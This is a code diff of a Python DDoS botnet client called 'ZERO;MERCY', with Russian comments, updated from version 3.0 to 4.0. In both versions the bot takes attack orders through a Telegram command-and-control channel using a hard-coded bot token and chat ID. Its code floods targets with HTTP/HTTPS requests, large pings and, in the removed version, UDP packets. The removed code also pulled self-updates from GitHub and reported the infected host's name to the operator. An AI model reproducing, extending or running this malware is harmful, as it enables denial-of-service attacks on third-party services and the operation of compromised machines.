@@ -1,171 +1,124 @@
 #!/usr/bin/env python3
+#!/usr/bin/env python3
 """
-ZERO;MERCY DDoS BOT v3.0
-Авто-обновление с GitHub, Telegram C&C, Многопоточный флуд
+ZERO;MERCY DDoS BOT v4.0 — Ролевая модель
+Тип зомби определяется при активации
 """
 
 import os
 import sys
-import subprocess
+import random
+import time
+import socket
 import requests
 import threading
-import time
-import random
-import socket
-import json
+import urllib3
 from datetime import datetime
 
+urllib3.disable_warnings()
+
 # ==================== КОНФИГ ====================
-GITHUB_RAW = "https://github.com/framesashaWORK/superdodos/blob/main/winrar.py"
+GITHUB_RAW = "https://raw.githubusercontent.com/framesashaWORK/superdodos/main/winrar.py"
 TELEGRAM_BOT_TOKEN = "7360078356:AAFqx5Hff-HElXCg6gOlnTm6tz54-Kvpumg"
 TELEGRAM_CHAT_ID = 1437383892
-VERSION = "3.0"
+
+# Определяем тип зомби при запуске
+# 60% — тип1, 20% — тип2, 20% — тип3
+zombie_type = random.choices([1, 2, 3], weights=[60, 20, 20])[0]
 
 target = ""
-last_update_id = 0
 running = True
-
-# ==================== АВТО-ОБНОВЛЕНИЕ ====================
-def check_update():
-    """Проверяет новую версию на GitHub"""
-    try:
-        r = requests.get(GITHUB_RAW, timeout=10)
-        if r.status_code == 200:
-            new_content = r.text
-            # Ищем версию в новом файле
-            import re
-            new_version = re.search(r'VERSION = "([^"]+)"', new_content)
-            if new_version and new_version.group(1) != VERSION:
-                # Обновляемся
-                with open(__file__, 'w') as f:
-                    f.write(new_content)
-                # Рестарт
-                os.execv(sys.executable, ['python3'] + sys.argv)
-    except:
-        pass
 
 # ==================== TELEGRAM C&C ====================
 def send_message(text):
-    """Отправляет сообщение командиру"""
     try:
         url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
-        requests.post(url, json={"chat_id": TELEGRAM_CHAT_ID, "text": text}, timeout=5)
+        requests.post(url, json={"chat_id": TELEGRAM_CHAT_ID, "text": f"[TYPE{zombie_type}] {text}"}, timeout=5)
     except:
         pass
 
 def telegram_listener():
-    """Слушает команды из Telegram"""
-    global target, last_update_id, running
-    
+    global target, running
+    last_id = 0
     while running:
         try:
             url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/getUpdates"
-            params = {"offset": last_update_id + 1, "timeout": 30}
-            r = requests.get(url, params=params, timeout=35)
-            data = r.json()
-            
-            for update in data.get("result", []):
-                last_update_id = update["update_id"]
+            r = requests.get(url, params={"offset": last_id + 1, "timeout": 30}, timeout=35)
+            for update in r.json().get("result", []):
+                last_id = update["update_id"]
                 msg = update.get("message", {})
-                chat_id = msg.get("chat", {}).get("id")
-                
-                # Только командир может управлять
-                if chat_id != TELEGRAM_CHAT_ID:
-                    continue
-                    
-                text = msg.get("text", "")
-                
-                if text.startswith("/attack"):
-                    parts = text.split()
-                    if len(parts) > 1:
-                        target = parts[1]
-                        send_message(f"🎯 Атака начата на {target}")
-                        
-                elif text == "/stop":
-                    target = ""
-                    send_message("🛑 Атака остановлена")
-                    
-                elif text == "/status":
-                    send_message(f"✅ Бот активен\n🎯 Цель: {target if target else 'нет'}\n📦 Версия: {VERSION}")
-                    
-                elif text == "/update":
-                    send_message("🔄 Обновление...")
-                    check_update()
-                    
-                elif text == "/ping":
-                    send_message("pong 🏓")
-                    
-        except Exception as e:
+                if msg.get("chat", {}).get("id") == TELEGRAM_CHAT_ID:
+                    text = msg.get("text", "")
+                    if text.startswith("/attack"):
+                        target = text.split()[1]
+                        send_message(f"🎯 Атакуем {target}")
+                    elif text == "/stop":
+                        target = ""
+                        send_message("🛑 Стоп")
+                    elif text == "/status":
+                        send_message(f"✅ Жив, тип {zombie_type}, цель: {target or 'нет'}")
+        except:
             pass
-        time.sleep(1)
+        time.sleep(2)
 
-# ==================== АТАКИ ====================
-def http_flood():
-    """HTTP/HTTPS флуд"""
+# ==================== ТИП 1: HTTP/HTTPS ФЛУД ====================
+def type1_http_flood():
     global target
     session = requests.Session()
-    headers = {
-        'User-Agent': random.choice([
-            'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
-            'Mozilla/5.0 (Linux; Android 10; SM-G973F) AppleWebKit/537.36',
-            'Mozilla/5.0 (iPhone; CPU iPhone OS 14_0 like Mac OS X) AppleWebKit/605.1.15'
-        ]),
-        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
-        'Accept-Language': 'ru-RU,ru;q=0.8,en-US;q=0.5,en;q=0.3',
-        'Connection': 'keep-alive'
-    }
-    
     while running:
         if target:
             try:
-                # GET с рандомным параметром
-                url = target + f"?_={random.randint(1,999999)}&t={int(time.time()*1000)}"
-                session.get(url, headers=headers, timeout=2)
-                
-                # POST с данными
-                session.post(target, data={'x': 'y' * 500}, headers=headers, timeout=2)
+                url = target + f"?_={random.randint(1,999999)}&t={time.time()}"
+                session.get(url, timeout=3, verify=False)
+                session.post(target, data={'x': 'y' * 500}, timeout=3, verify=False)
             except:
                 pass
-        time.sleep(0.0001)
+        time.sleep(0.001)
 
-def udp_flood():
-    """UDP флуд (для IoT)"""
+# ==================== ТИП 2: ГИГАНТСКИЕ PING ====================
+def type2_ping_flood():
     global target
+    # Требует root, иначе просто пропускаем
+    if os.geteuid() != 0:
+        return
     while running:
         if target:
             try:
-                # Парсим хост и порт из target
-                host = target.replace('http://', '').replace('https://', '').split('/')[0].split(':')[0]
-                port = 80
-                if ':' in target:
-                    port = int(target.split(':')[1].split('/')[0])
-                    
-                sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-                sock.sendto(b'\x00' * 1024, (host, port))
-                sock.close()
+                host = target.replace('http://', '').replace('https://', '').split('/')[0]
+                # ping с максимальным размером 65,507 байт
+                os.system(f"ping -c 1 -s 65507 {host} > /dev/null 2>&1 &")
             except:
                 pass
-        time.sleep(0.0001)
+        time.sleep(0.01)
+
+# ==================== ТИП 3: БЫСТРЫЙ СПАМЕР ====================
+def type3_fast_spammer():
+    global target
+    session = requests.Session()
+    session.headers.update({'Connection': 'keep-alive'})
+    while running:
+        if target:
+            try:
+                # Минимальный запрос, максимальная скорость
+                session.get(target, timeout=1, verify=False)
+            except:
+                pass
+        time.sleep(0.0001)  # асинхронная скорость
 
 # ==================== ЗАПУСК ====================
 def main():
-    """Главный поток"""
-    send_message(f"🔥 ZERO;MERCY бот активирован\n💻 Хост: {socket.gethostname()}\n📦 Версия: {VERSION}")
+    send_message(f"🔥 Зомби активирован | Тип: {zombie_type}")
     
-    # Запускаем потоки
-    threads = [
-        threading.Thread(target=telegram_listener, daemon=True),
-        threading.Thread(target=http_flood, daemon=True),
-        threading.Thread(target=udp_flood, daemon=True)
-    ]
+    # Запускаем слушателя команд
+    threading.Thread(target=telegram_listener, daemon=True).start()
     
-    for t in threads:
-        t.start()
-    
-    # Проверка обновлений раз в час
-    while running:
-        time.sleep(3600)
-        check_update()
+    # Запускаем атаку в зависимости от типа
+    if zombie_type == 1:
+        type1_http_flood()
+    elif zombie_type == 2:
+        type2_ping_flood()
+    else:
+        type3_fast_spammer()
 
 if __name__ == "__main__":
     main()
